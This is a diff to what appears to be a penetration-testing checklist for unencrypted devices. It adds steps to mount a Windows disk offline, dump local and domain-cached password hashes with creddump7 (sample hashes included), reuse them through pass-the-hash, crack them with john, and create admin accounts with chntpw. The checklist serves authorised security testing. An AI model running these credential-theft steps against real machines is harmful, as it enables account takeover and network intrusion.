@@ -16,6 +16,8 @@ Encryption should cover the entire Operating System and the data.
 - Contribution needed
 ```
 ### Windows
+Mount Windows hard drive from a Live OS or with a external hard drive plug.  
+In modern distributions, the OS is not actually closed at shutdown and the hard drive can refuse to be mounted. Workaround consists to perform fsck on this hard drive:  
 ```diff
 - Contribution needed
 ```
@@ -32,9 +34,34 @@ Encryption should cover the entire Operating System and the data.
 - Contribution needed
 ```
 
+## Loot and pivoting
+### Windows
+Gather local and domain cached hashes with (https://github.com/Neohapsis/creddump7):
+```
+# ./pwdump.py (for local hashes)
+usage: ./pwdump.py <system hive> <SAM hive>
+
+# ./lsadump.py (for dumping lsa secret)
+usage: ./lsadump.py <system hive> <security hive> <true(vista/7)/false(XP)>
+
+# ./cachedump.py (for domain cached hashes)
+usage: ./cachedump.py <system hive> <security hive> <true(vista/7)/false(XP)>
+
+# ./cachedump.py /mnt/win/Windows/System32/config/SYSTEM /mnt/win/Windows/System32/config/SECURITY true |tee hashes
+nharpsis:6b29dfa157face3f3d8db489aec5cc12:acme:acme.local
+god:25bd785b8ff1b7fa3a9b9e069a5e7de7:acme:acme.local
+```
+Reuse local hashes through PTH technique with `psexec`, `crackmapexec`, ...  
+ 
+Break the domain cached hashes with `john` or `hashcat`:
+```
+# john --format=mscash2 --wordlist=/usr/share/wordlists/rockyou.txt hashes
+```
+Modify SAM with `chntpw` to create new admin user or modify existing ones (enable, disable, blank password)  
+
 ## Criticality
 Considering a reasonable occurrence of one lost/theft every two years for medium sized enterprises, non encrypted devices criticality is defined as:
 * Critical for roaming devices
 * High for local devices in a sensitive network (banking, defense, ...)
-* Medium for local devices in a usual network
+* Medium for local devices in an usual network
 
